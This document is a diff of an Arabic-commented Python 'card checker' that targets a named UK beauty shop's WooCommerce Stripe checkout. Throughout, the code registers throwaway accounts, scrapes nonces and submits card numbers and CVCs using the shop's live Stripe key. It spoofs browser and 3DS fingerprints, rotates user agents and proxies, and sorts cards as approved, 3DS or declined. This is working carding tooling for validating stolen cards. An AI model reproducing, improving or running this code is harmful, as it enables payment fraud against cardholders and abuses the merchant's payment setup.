@@ -4,63 +4,92 @@
 ║  المطور: @VT_TS  |  القناة: @Obeidachkbot                            ║
 ║  © جميع الحقوق محفوظة                                                ║
 ╚══════════════════════════════════════════════════════════════════════╝
+
+بوابة Stripe Auth: cucciobeauty.co.uk
+يدعم: فحص بطاقة واحدة + كومبو + بروكسي + 3DS
 """
 
-import os
-import time
-import requests
-import random
-import uuid
-import secrets
 import re
+import time
+import uuid
 import sys
-import threading
+import os
+import secrets
+import random
 from datetime import datetime
+from typing import Any, Dict, List, Optional, Tuple
 from urllib.parse import quote, unquote, urlencode
 
 try:
-    from colorama import Fore, Style, init
-    init(autoreset=True)
+    import requests
+    from user_agent import generate_user_agent
 except ImportError:
-    # fallback بسيط إذا colorama غير مثبت
-    class Fore:
-        LIGHTGREEN_EX = ""; LIGHTWHITE_EX = ""; LIGHTBLACK_EX = ""
-        LIGHTRED_EX = ""; YELLOW = ""; CYAN = ""; LIGHTYELLOW_EX = ""
-        LIGHTCYAN_EX = ""; WHITE = ""
-    class Style:
-        RESET_ALL = ""
-    def init(autoreset=True): pass
+    import subprocess
+    subprocess.check_call([sys.executable, "-m", "pip", "install", "requests", "user-agent"])
+    import requests
+    from user_agent import generate_user_agent
 
-try:
-    import pyfiglet
-except ImportError:
-    pyfiglet = None
-
-# ─────────────────── إعدادات ───────────────────
+# ─────────────────── إعدادات البوابة ───────────────────
 LINK = "https://cucciobeauty.co.uk"
 GATEWAY_NAME = "Stripe Auth"
 
-# ─────────────────── حقوقك ───────────────────
+# ─────────────────── الألوان ───────────────────
+class C:
+    RESET  = "\033[0m"
+    BOLD   = "\033[1m"
+    DIM    = "\033[2m"
+    RED    = "\033[91m"
+    GREEN  = "\033[92m"
+    YELLOW = "\033[93m"
+    BLUE   = "\033[94m"
+    MAGENTA= "\033[95m"
+    CYAN   = "\033[96m"
+    WHITE  = "\033[97m"
+    GRAY   = "\033[90m"
+
+# ─────────────────── الشعار ───────────────────
+LOGO = f"""
+{C.CYAN}{C.BOLD}
+   ▄▄▄       ▄▄▄▄▄▄▄▄   ▄▄▄▄▄▄▄▄   ▄▄▄▄▄▄▄▄   ▄▄▄▄▄▄▄▄
+  ▐███▌     ▐████████▌ ▐████████▌ ▐████████▌ ▐████████▌
+  ██████▄   ████▌  ████▌████▌  ████▌████▌  ████▌████▌  ████▌
+ ████████▄  ████████▌ ████████▌ ████████▌ ████████▌
+ ████▌ ████▌████▌  ████▌████▌  ████▌████▌  ████▌████▌  ████▌
+ ████▌  ████▌████████▌ ▐████████▌ ▐████████▌ ▐████████▌
+  ▀▀     ▀▀  ▀▀▀▀▀▀▀▀   ▀▀▀▀▀▀▀▀   ▀▀▀▀▀▀▀▀   ▀▀▀▀▀▀▀▀
+{C.RESET}
+{C.MAGENTA}{C.BOLD}        ☠  𝑨𝑩𝑩𝑨𝑺 ☠  CARD CHECKER  ☠{C.RESET}
+{C.YELLOW}   ─────────────────────────────────────────────────────{C.RESET}
+{C.GREEN}   📢 قناة التيليجرام : {C.BOLD}@Obeidachkbot{C.RESET}
+{C.GREEN}   👤 المطور          : {C.BOLD}@VT_TS{C.RESET}
+{C.YELLOW}   ─────────────────────────────────────────────────────{C.RESET}
+{C.GRAY}   ⚡ السرعة     ⚡ الدقة     ⚡ الاحترافية{C.RESET}
+"""
+
+# ─────────────────── رسائل الرفض ───────────────────
+DECLINE_MESSAGES = (
+    'Your card was declined.',
+    'Your card could not be set up for future usage.',
+    'Your card number is incorrect.',
+    'Your card has expired.',
+    'Your CVC number is incorrect.',
+    'Your card does not support this type of purchase.',
+    'Your card was declined. Your request was in live mode, but used a known test card.',
+)
+
+# ─────────────────── ثوابت البوت ───────────────────
 STRIPE_CREDIT  = "𝙊𝘽𝙀𝙄𝘿𝘼 ☠ Stripe Checker"
 STRIPE_CHANNEL = "@Obeidachkbot"
 STRIPE_DEV     = "@VT_TS"
 
-# ─────────────────── ثوابت البوابة ───────────────────
+# ─────────────────── ثوابت البوابة (cucciobeauty) ───────────────────
 STRIPE_PK = (
     "pk_live_51JEunOFB9sxchd5wgpRZnP6VAcniiIT3GWrIFzvKSFRDhg8i8Y02LWk7"
     "DpmumzYLOfX5sv7yQJllm3Ir7pqSCBNq00eOAzeWWn"
 )
 STRIPE_VERSION = "2025-09-30.clover"
 
-PROXY_TARGET = "https://sakukshop.com/"
-PROXY_UA = (
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-    "(KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36"
-)
-PROXY_SCHEMES = ("http", "https", "socks4", "socks4a", "socks5", "socks5h")
-ANSI = re.compile(r"\x1b\[[0-9;]*m")
-
-Browser = [
+BROWSER_UAS = [
     "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36",
@@ -68,16 +97,42 @@ Browser = [
     "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
 ]
 
+# ✨ قائمة الإيميلات (خارج f-string)
+EMAIL_DOMAINS = [
+    'gmail.com', 'yahoo.com', 'outlook.com', 'proton.me', 'icloud.com',
+    'hotmail.com', 'mailgun.co', 'momoi.re', 'protonmail.com', 'yandex.com',
+]
+
+
 # ─────────────────── دوال مساعدة ───────────────────
-def gstr(source: str, start: str, end: str):
+def find(pattern: str, text: str) -> Optional[str]:
+    m = re.search(pattern, text)
+    return m.group(1) if m else None
+
+
+def gstr(source: str, start: str, end: str) -> Optional[str]:
     try:
         return source.split(start, 1)[1].split(end, 1)[0]
     except IndexError:
         return ""
 
 
+def classify(result: str):
+    low = (result or "").lower()
+    if result in ("Approved", "succeeded"):
+        return "CHARGED", C.GREEN, "✅"
+    if "3ds" in low or "requires_action" in low or "authentication" in low:
+        return "3DS", C.YELLOW, "🔐"
+    if ("declined" in low or "incorrect" in low or "expired" in low
+            or "could not" in low or "failed" in low):
+        return "DECLINED", C.RED, "❌"
+    if ("no option" in low or "not found" in low or "empty" in low
+            or "timeout" in low or "error" in low):
+        return "ERROR", C.YELLOW, "⚠️"
+    return "UNKNOWN", C.MAGENTA, "❓"
+
+
 def classify_simple(result: str):
-    """تصنيف بدون ألوان (للبوت)."""
     low = (result or "").lower()
     if result in ("Approved", "succeeded"):
         return "CHARGED", "✅"
@@ -106,7 +161,7 @@ def _fmt_proxy(p: str) -> str:
     return f"http://{p}"
 
 
-def _parse_card(ccx: str):
+def _parse_card(ccx: str) -> Optional[Tuple[str, str, str, str]]:
     parts = [part.strip() for part in ccx.strip().split('|')]
     if len(parts) != 4:
         return None
@@ -127,12 +182,8 @@ def _parse_card(ccx: str):
     return number, month, year, cvc
 
 
-# ─────────────────── الدالة الرئيسية (نفس donate) ───────────────────
-def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
-    """
-    فحص بطاقة عبر Stripe Auth — cucciobeauty.co.uk.
-    يعيد: 'succeeded' | 'requires_action' | 'declined' | رسالة خطأ
-    """
+# ─────────────────── الدالة الرئيسية ───────────────────
+def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 30) -> str:
     parsed = _parse_card(ccx)
     if not parsed:
         return 'Invalid card format ⚠️'
@@ -140,11 +191,10 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
 
     email = (
         f"{secrets.token_hex(3)}{int(time.time()*1000)%100000}"
-        f"@{random.choice(['gmail.com','yahoo.com','outlook.com','proton.me',"
-        f"'icloud.com','hotmail.com','mailgun.co','momoi.re','protonmail.com','yandex.com'])}"
+        f"@{random.choice(EMAIL_DOMAINS)}"
     )
     timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-    brwser = random.choice(Browser)
+    ua = random.choice(BROWSER_UAS)
 
     ss = requests.Session()
     if proxy:
@@ -153,24 +203,24 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
 
     # 1) my-account
     try:
-        headers = {
-            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8',
-            'accept-language': 'en-US,en;q=0.9,id;q=0.8',
-            'cache-control': 'no-cache',
-            'dnt': '1',
-            'pragma': 'no-cache',
-            'priority': 'u=0, i',
-            'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
-            'sec-ch-ua-mobile': '?0',
-            'sec-ch-ua-platform': '"Windows"',
-            'sec-fetch-dest': 'document',
-            'sec-fetch-mode': 'navigate',
-            'sec-fetch-site': 'none',
-            'sec-fetch-user': '?1',
-            'upgrade-insecure-requests': '1',
-            'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36',
-        }
-        response = ss.get(f'{LINK}/my-account/', headers=headers, timeout=timeout)
+        r = ss.get(f'{LINK}/my-account/', timeout=timeout,
+                   headers={
+                       'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8',
+                       'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+                       'cache-control': 'no-cache',
+                       'dnt': '1',
+                       'pragma': 'no-cache',
+                       'priority': 'u=0, i',
+                       'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
+                       'sec-ch-ua-mobile': '?0',
+                       'sec-ch-ua-platform': '"Windows"',
+                       'sec-fetch-dest': 'document',
+                       'sec-fetch-mode': 'navigate',
+                       'sec-fetch-site': 'none',
+                       'sec-fetch-user': '?1',
+                       'upgrade-insecure-requests': '1',
+                       'user-agent': ua,
+                   })
     except requests.exceptions.ProxyError:
         return 'Proxy error ⚠️'
     except requests.exceptions.ConnectTimeout:
@@ -182,56 +232,59 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
     except Exception as e:
         return f'Connection error ⚠️ ({type(e).__name__})'
 
-    regnonce = gstr(response.text, 'name="woocommerce-register-nonce" value="', '"')
+    regnonce = gstr(r.text, 'name="woocommerce-register-nonce" value="', '"')
     if not regnonce:
         return 'Page not found ⚠️'
 
     # 2) Register
     try:
-        headers = {
-            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8',
-            'accept-language': 'en-US,en;q=0.9,id;q=0.8',
-            'cache-control': 'no-cache',
-            'content-type': 'application/x-www-form-urlencoded',
-            'dnt': '1',
-            'origin': LINK,
-            'pragma': 'no-cache',
-            'priority': 'u=0, i',
-            'referer': f'{LINK}/my-account/',
-            'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
-            'sec-ch-ua-mobile': '?0',
-            'sec-ch-ua-platform': '"Windows"',
-            'sec-fetch-dest': 'document',
-            'sec-fetch-mode': 'navigate',
-            'sec-fetch-site': 'same-origin',
-            'sec-fetch-user': '?1',
-            'upgrade-insecure-requests': '1',
-            'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36',
-        }
-        data = {
-            'email': email,
-            'mailchimp_woocommerce_newsletter': '1',
-            'wc_order_attribution_source_type': 'organic',
-            'wc_order_attribution_referrer': 'https://www.google.com/',
-            'wc_order_attribution_utm_campaign': '(none)',
-            'wc_order_attribution_utm_source': 'google',
-            'wc_order_attribution_utm_medium': 'organic',
-            'wc_order_attribution_utm_content': '(none)',
-            'wc_order_attribution_utm_id': '(none)',
-            'wc_order_attribution_utm_term': '(none)',
-            'wc_order_attribution_utm_source_platform': '(none)',
-            'wc_order_attribution_utm_creative_format': '(none)',
-            'wc_order_attribution_utm_marketing_tactic': '(none)',
-            'wc_order_attribution_session_entry': f'{LINK}/privacy-policy/',
-            'wc_order_attribution_session_start_time': timestamp,
-            'wc_order_attribution_session_pages': '1',
-            'wc_order_attribution_session_count': '2',
-            'wc_order_attribution_user_agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36',
-            'woocommerce-register-nonce': regnonce,
-            '_wp_http_referer': '/my-account/',
-            'register': 'Register',
-        }
-        response = ss.post(f'{LINK}/my-account/', headers=headers, data=data, timeout=timeout)
+        ss.post(
+            f'{LINK}/my-account/',
+            headers={
+                'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8',
+                'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+                'cache-control': 'no-cache',
+                'content-type': 'application/x-www-form-urlencoded',
+                'dnt': '1',
+                'origin': LINK,
+                'pragma': 'no-cache',
+                'priority': 'u=0, i',
+                'referer': f'{LINK}/my-account/',
+                'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
+                'sec-ch-ua-mobile': '?0',
+                'sec-ch-ua-platform': '"Windows"',
+                'sec-fetch-dest': 'document',
+                'sec-fetch-mode': 'navigate',
+                'sec-fetch-site': 'same-origin',
+                'sec-fetch-user': '?1',
+                'upgrade-insecure-requests': '1',
+                'user-agent': ua,
+            },
+            data={
+                'email': email,
+                'mailchimp_woocommerce_newsletter': '1',
+                'wc_order_attribution_source_type': 'organic',
+                'wc_order_attribution_referrer': 'https://www.google.com/',
+                'wc_order_attribution_utm_campaign': '(none)',
+                'wc_order_attribution_utm_source': 'google',
+                'wc_order_attribution_utm_medium': 'organic',
+                'wc_order_attribution_utm_content': '(none)',
+                'wc_order_attribution_utm_id': '(none)',
+                'wc_order_attribution_utm_term': '(none)',
+                'wc_order_attribution_utm_source_platform': '(none)',
+                'wc_order_attribution_utm_creative_format': '(none)',
+                'wc_order_attribution_utm_marketing_tactic': '(none)',
+                'wc_order_attribution_session_entry': f'{LINK}/privacy-policy/',
+                'wc_order_attribution_session_start_time': timestamp,
+                'wc_order_attribution_session_pages': '1',
+                'wc_order_attribution_session_count': '2',
+                'wc_order_attribution_user_agent': ua,
+                'woocommerce-register-nonce': regnonce,
+                '_wp_http_referer': '/my-account/',
+                'register': 'Register',
+            },
+            timeout=timeout,
+        )
     except requests.exceptions.ProxyError:
         return 'Proxy error ⚠️'
     except requests.exceptions.RequestException as e:
@@ -239,25 +292,28 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
 
     # 3) payment-methods
     try:
-        headers = {
-            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8',
-            'accept-language': 'en-US,en;q=0.9,id;q=0.8',
-            'cache-control': 'no-cache',
-            'dnt': '1',
-            'pragma': 'no-cache',
-            'priority': 'u=0, i',
-            'referer': f'{LINK}/my-account/',
-            'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
-            'sec-ch-ua-mobile': '?0',
-            'sec-ch-ua-platform': '"Windows"',
-            'sec-fetch-dest': 'document',
-            'sec-fetch-mode': 'navigate',
-            'sec-fetch-site': 'same-origin',
-            'sec-fetch-user': '?1',
-            'upgrade-insecure-requests': '1',
-            'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36',
-        }
-        response = ss.get(f'{LINK}/my-account/payment-methods/', headers=headers, timeout=timeout)
+        ss.get(
+            f'{LINK}/my-account/payment-methods/',
+            headers={
+                'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8',
+                'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+                'cache-control': 'no-cache',
+                'dnt': '1',
+                'pragma': 'no-cache',
+                'priority': 'u=0, i',
+                'referer': f'{LINK}/my-account/',
+                'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
+                'sec-ch-ua-mobile': '?0',
+                'sec-ch-ua-platform': '"Windows"',
+                'sec-fetch-dest': 'document',
+                'sec-fetch-mode': 'navigate',
+                'sec-fetch-site': 'same-origin',
+                'sec-fetch-user': '?1',
+                'upgrade-insecure-requests': '1',
+                'user-agent': ua,
+            },
+            timeout=timeout,
+        )
     except requests.exceptions.ProxyError:
         return 'Proxy error ⚠️'
     except requests.exceptions.RequestException as e:
@@ -265,54 +321,39 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
 
     # 4) add-payment-method
     try:
-        headers = {
-            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8',
-            'accept-language': 'en-US,en;q=0.9,id;q=0.8',
-            'cache-control': 'no-cache',
-            'dnt': '1',
-            'pragma': 'no-cache',
-            'priority': 'u=0, i',
-            'referer': f'{LINK}/my-account/payment-methods/',
-            'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
-            'sec-ch-ua-mobile': '?0',
-            'sec-ch-ua-platform': '"Windows"',
-            'sec-fetch-dest': 'document',
-            'sec-fetch-mode': 'navigate',
-            'sec-fetch-site': 'same-origin',
-            'sec-fetch-user': '?1',
-            'upgrade-insecure-requests': '1',
-            'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36',
-        }
-        response = ss.get(f'{LINK}/my-account/add-payment-method/', headers=headers, timeout=timeout)
+        r = ss.get(
+            f'{LINK}/my-account/add-payment-method/',
+            headers={
+                'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8',
+                'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+                'cache-control': 'no-cache',
+                'dnt': '1',
+                'pragma': 'no-cache',
+                'priority': 'u=0, i',
+                'referer': f'{LINK}/my-account/payment-methods/',
+                'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
+                'sec-ch-ua-mobile': '?0',
+                'sec-ch-ua-platform': '"Windows"',
+                'sec-fetch-dest': 'document',
+                'sec-fetch-mode': 'navigate',
+                'sec-fetch-site': 'same-origin',
+                'sec-fetch-user': '?1',
+                'upgrade-insecure-requests': '1',
+                'user-agent': ua,
+            },
+            timeout=timeout,
+        )
     except requests.exceptions.ProxyError:
         return 'Proxy error ⚠️'
     except requests.exceptions.RequestException as e:
         return f'Payment page error ⚠️ ({type(e).__name__})'
 
-    create_payment_intent = gstr(response.text, 'createAndConfirmSetupIntentNonce":"', '"')
+    create_payment_intent = gstr(r.text, 'createAndConfirmSetupIntentNonce":"', '"')
     if not create_payment_intent:
         return 'The add key was not found ⚠️'
 
     # 5) Stripe payment_methods
     try:
-        headers = {
-            'accept': 'application/json',
-            'accept-language': 'en-US,en;q=0.9,id;q=0.8',
-            'cache-control': 'no-cache',
-            'content-type': 'application/x-www-form-urlencoded',
-            'dnt': '1',
-            'origin': 'https://js.stripe.com',
-            'pragma': 'no-cache',
-            'priority': 'u=1, i',
-            'referer': 'https://js.stripe.com/',
-            'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
-            'sec-ch-ua-mobile': '?0',
-            'sec-ch-ua-platform': '"Windows"',
-            'sec-fetch-dest': 'empty',
-            'sec-fetch-mode': 'cors',
-            'sec-fetch-site': 'same-site',
-            'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36',
-        }
         data = (
             f'type=card&card[number]={cc}&card[cvc]={cvv}'
             f'&card[exp_year]={yy}&card[exp_month]={mm}'
@@ -337,47 +378,70 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
             f'&key={STRIPE_PK}'
             f'&_stripe_version={STRIPE_VERSION}'
         )
-        response = ss.post('https://api.stripe.com/v1/payment_methods',
-                           headers=headers, data=data, timeout=timeout)
+        r = ss.post(
+            'https://api.stripe.com/v1/payment_methods',
+            headers={
+                'accept': 'application/json',
+                'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+                'cache-control': 'no-cache',
+                'content-type': 'application/x-www-form-urlencoded',
+                'dnt': '1',
+                'origin': 'https://js.stripe.com',
+                'pragma': 'no-cache',
+                'priority': 'u=1, i',
+                'referer': 'https://js.stripe.com/',
+                'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
+                'sec-ch-ua-mobile': '?0',
+                'sec-ch-ua-platform': '"Windows"',
+                'sec-fetch-dest': 'empty',
+                'sec-fetch-mode': 'cors',
+                'sec-fetch-site': 'same-site',
+                'user-agent': ua,
+            },
+            data=data,
+            timeout=timeout,
+        )
     except requests.exceptions.ProxyError:
         return 'Proxy error ⚠️'
     except requests.exceptions.RequestException as e:
         return f'Stripe API error ⚠️ ({type(e).__name__})'
 
-    idpm = gstr(response.text, '"id": "', '"')
+    idpm = gstr(r.text, '"id": "', '"')
     if not idpm:
-        message = gstr(response.text, '"message": "', '"')
+        message = gstr(r.text, '"message": "', '"')
         return message or 'There is no option to add card ⚠️'
 
     # 6) Confirm SetupIntent
     try:
-        headers = {
-            'accept': '*/*',
-            'accept-language': 'en-US,en;q=0.9,id;q=0.8',
-            'cache-control': 'no-cache',
-            'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
-            'dnt': '1',
-            'origin': LINK,
-            'pragma': 'no-cache',
-            'priority': 'u=1, i',
-            'referer': f'{LINK}/my-account/add-payment-method/',
-            'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
-            'sec-ch-ua-mobile': '?0',
-            'sec-ch-ua-platform': '"Windows"',
-            'sec-fetch-dest': 'empty',
-            'sec-fetch-mode': 'cors',
-            'sec-fetch-site': 'same-origin',
-            'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36',
-            'x-requested-with': 'XMLHttpRequest',
-        }
-        data = {
-            'action': 'wc_stripe_create_and_confirm_setup_intent',
-            'wc-stripe-payment-method': idpm,
-            'wc-stripe-payment-type': 'card',
-            '_ajax_nonce': create_payment_intent,
-        }
-        response = ss.post(f'{LINK}/wp-admin/admin-ajax.php',
-                           headers=headers, data=data, timeout=timeout)
+        r = ss.post(
+            f'{LINK}/wp-admin/admin-ajax.php',
+            headers={
+                'accept': '*/*',
+                'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+                'cache-control': 'no-cache',
+                'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
+                'dnt': '1',
+                'origin': LINK,
+                'pragma': 'no-cache',
+                'priority': 'u=1, i',
+                'referer': f'{LINK}/my-account/add-payment-method/',
+                'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
+                'sec-ch-ua-mobile': '?0',
+                'sec-ch-ua-platform': '"Windows"',
+                'sec-fetch-dest': 'empty',
+                'sec-fetch-mode': 'cors',
+                'sec-fetch-site': 'same-origin',
+                'user-agent': ua,
+                'x-requested-with': 'XMLHttpRequest',
+            },
+            data={
+                'action': 'wc_stripe_create_and_confirm_setup_intent',
+                'wc-stripe-payment-method': idpm,
+                'wc-stripe-payment-type': 'card',
+                '_ajax_nonce': create_payment_intent,
+            },
+            timeout=timeout,
+        )
     except requests.exceptions.ProxyError:
         return 'Proxy error ⚠️'
     except requests.exceptions.RequestException as e:
@@ -385,7 +449,7 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
 
     # 7) Parse
     try:
-        res = response.json()
+        res = r.json()
     except ValueError:
         return 'Empty response ⚠️'
 
@@ -414,41 +478,46 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
                         'content-type': 'application/x-www-form-urlencoded',
                         'origin': 'https://acs.sibs.pt',
                         'referer': 'https://acs.sibs.pt/',
-                        'user-agent': brwser,
+                        'user-agent': ua,
                     },
-                    data={
-                        'threeDSMethodData': 'eyJ0aHJlZURTU2VydmVyVHJhbnNJRCI6IjA2MzBhNjJkLTMxYTAtNGNlMS1hOWE2LTI5N2FmNDI4ZTg0YSJ9',
-                    },
+                    data={'threeDSMethodData': 'eyJ0aHJlZURTU2VydmVyVHJhbnNJRCI6IjA2MzBhNjJkLTMxYTAtNGNlMS1hOWE2LTI5N2FmNDI4ZTg0YSJ9'},
                     timeout=timeout,
                 )
             except Exception:
                 pass
 
             try:
-                data_3ds = {
-                    "source": three_ds_source,
-                    "browser": f'{{"fingerprintAttempted":true,"fingerprintData":"eyJ0aHJlZURTU2VydmVyVHJhbnNJRCI6IjA2MzBhNjJkLTMxYTAtNGNlMS1hOWE2LTI5N2FmNDI4ZTg0YSJ9","challengeWindowSize":"05","threeDSCompInd":"Y","browserJavaEnabled":false,"browserJavascriptEnabled":true,"browserLanguage":"en-US","browserColorDepth":"32","browserScreenHeight":"864","browserScreenWidth":"1536","browserTZ":"-420","browserUserAgent":"{brwser}"}}',
-                    "one_click_authn_device_support[hosted]": "true",
-                    "one_click_authn_device_support[same_origin_frame]": "false",
-                    "one_click_authn_device_support[spc_eligible]": "true",
-                    "one_click_authn_device_support[webauthn_eligible]": "false",
-                    "one_click_authn_device_support[publickey_credentials_get_allowed]": "true",
-                    "frontend_execution": "eyJmaW5nZXJwcmludE91dGNvbWUiOiJjYXB0dXJlZCIsImZpbmdlcnByaW50Q29tcGxldGVkQXQiOjE3NzgxNTg2NzE3MzcsImZpbmdlcnByaW50VGltZW91dCI6MTAsImZpbmdlcnByaW50U3RhcnRlZEF0IjoxNzc4MTU4NjY4NTI2fQ==",
-                    "key": STRIPE_PK,
-                    "_stripe_account": merchant,
-                }
-                ss.post('https://api.stripe.com/v1/3ds2/authenticate',
-                        headers={
-                            'accept': 'application/json',
-                            'cache-control': 'no-cache',
-                            'content-type': 'application/x-www-form-urlencoded',
-                            'origin': 'https://js.stripe.com',
-                            'pragma': 'no-cache',
-                            'priority': 'u=1, i',
-                            'referer': 'https://js.stripe.com/',
-                            'user-agent': brwser,
-                        },
-                        data=urlencode(data_3ds), timeout=timeout)
+                ss.post(
+                    'https://api.stripe.com/v1/3ds2/authenticate',
+                    headers={
+                        'accept': 'application/json',
+                        'content-type': 'application/x-www-form-urlencoded',
+                        'origin': 'https://js.stripe.com',
+                        'referer': 'https://js.stripe.com/',
+                        'user-agent': ua,
+                    },
+                    data=urlencode({
+                        "source": three_ds_source,
+                        "browser": (
+                            '{"fingerprintAttempted":true,"fingerprintData":'
+                            '"eyJ0aHJlZURTU2VydmVyVHJhbnNJRCI6IjA2MzBhNjJkLTMxYTAtNGNlMS1hOWE2LTI5N2FmNDI4ZTg0YSJ9",'
+                            '"challengeWindowSize":"05","threeDSCompInd":"Y",'
+                            '"browserJavaEnabled":false,"browserJavascriptEnabled":true,'
+                            '"browserLanguage":"en-US","browserColorDepth":"32",'
+                            '"browserScreenHeight":"864","browserScreenWidth":"1536",'
+                            f'"browserTZ":"-420","browserUserAgent":"{ua}"}}'
+                        ),
+                        "one_click_authn_device_support[hosted]": "true",
+                        "one_click_authn_device_support[same_origin_frame]": "false",
+                        "one_click_authn_device_support[spc_eligible]": "true",
+                        "one_click_authn_device_support[webauthn_eligible]": "false",
+                        "one_click_authn_device_support[publickey_credentials_get_allowed]": "true",
+                        "frontend_execution": "eyJmaW5nZXJwcmludE91dGNvbWUiOiJjYXB0dXJlZCIsImZpbmdlcnByaW50Q29tcGxldGVkQXQiOjE3NzgxNTg2NzE3MzcsImZpbmdlcnByaW50VGltZW91dCI6MTAsImZpbmdlcnByaW50U3RhcnRlZEF0IjoxNzc4MTU4NjY4NTI2fQ==",
+                        "key": STRIPE_PK,
+                        "_stripe_account": merchant,
+                    }),
+                    timeout=timeout,
+                )
             except Exception:
                 pass
 
@@ -462,7 +531,7 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
                             'key': STRIPE_PK,
                             '_stripe_account': merchant,
                         },
-                        headers={'accept': 'application/json', 'user-agent': brwser},
+                        headers={'accept': 'application/json', 'user-agent': ua},
                         timeout=timeout,
                     )
                     try:
@@ -487,21 +556,39 @@ def Paymnt(ccx: str, proxy=None, timeout: int = 30) -> str:
         msg = err.get("message") or err.get("code") or "Declined"
         return str(msg)[:160]
 
-    message = gstr(response.text, '"message":"', '"')
+    message = gstr(r.text, '"message":"', '"')
     if message:
         return message
 
-    return response.text[:200] if response.text else 'Empty response ⚠️'
+    for text in DECLINE_MESSAGES:
+        if text in r.text:
+            return text
+
+    return r.text[:200] if r.text else 'Empty response ⚠️'
 
 
 check_card = Paymnt
 
 
-if __name__ == '__main__':
+def _cli():
     os.system('clear' if os.name == 'posix' else 'cls')
-    print(f"Gateway: {GATEWAY_NAME}")
-    card = input("Card (cc|mm|yy|cvv): ").strip()
-    proxy = input("Proxy (optional): ").strip() or None
+    print(LOGO)
+    card = input(f"{C.YELLOW}╰─➤ Card (cc|mm|yy|cvv): {C.WHITE}").strip()
+    proxy = input(f"{C.YELLOW}╰─➤ Proxy (optional): {C.WHITE}").strip() or None
+    print(f"{C.GRAY}  ⏳ جاري الفحص...{C.RESET}")
     t0 = time.time()
-    r = Paymnt(card, proxy)
-    print(f"Result: {r}  ({round(time.time() - t0, 2)}s)")
+    result = Paymnt(card, proxy)
